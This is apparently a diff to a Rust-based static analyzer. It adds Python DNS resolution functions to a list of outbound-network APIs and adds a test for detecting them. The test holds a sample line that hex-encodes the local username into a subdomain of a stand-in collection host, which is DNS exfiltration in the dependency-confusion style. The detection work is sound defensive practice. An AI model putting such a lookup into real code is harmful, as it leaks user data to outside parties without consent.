@@ -429,6 +429,18 @@ const NET_FNS: &[&str] = &[
     "http.client.HTTPSConnection",
     "socket.socket",
     "socket.create_connection",
+    // DNS lookups reach the network too, and carry data out in the name they look up (the
+    // usual channel of dependency-confusion probes).
+    "socket.gethostbyname",
+    "socket.gethostbyname_ex",
+    "socket.gethostbyaddr",
+    "socket.getaddrinfo",
+    "dns.resolver.resolve",
+    "dns.resolver.query",
+    "dns.resolver.Resolver",
+    "dns.query.udp",
+    "dns.query.tcp",
+    "dns.query.https",
     "ftplib.FTP",
     "ftplib.FTP_TLS",
     "smtplib.SMTP",
@@ -1688,6 +1700,22 @@ mod tests {
                 "load subprocess.run",
             ]
         );
+    }
+
+    #[test]
+    fn dns_lookups_reach_the_network() {
+        let src = "import socket, getpass\n\
+                   from dns import resolver\n\
+                   socket.gethostbyname(getpass.getuser().encode().hex() + '.collect.example.invalid')\n\
+                   resolver.resolve('x.example.invalid', 'TXT')\n\
+                   socket.gethostname()\n";
+        let caps: Vec<String> = analyze(src)
+            .facts
+            .iter()
+            .filter(|f| f.capability == Capability::NetOutbound)
+            .map(|f| format!("{} {}", f.line, f.api))
+            .collect();
+        assert_eq!(caps, ["3 socket.gethostbyname", "4 dns.resolver.resolve"]);
     }
 
     #[test]
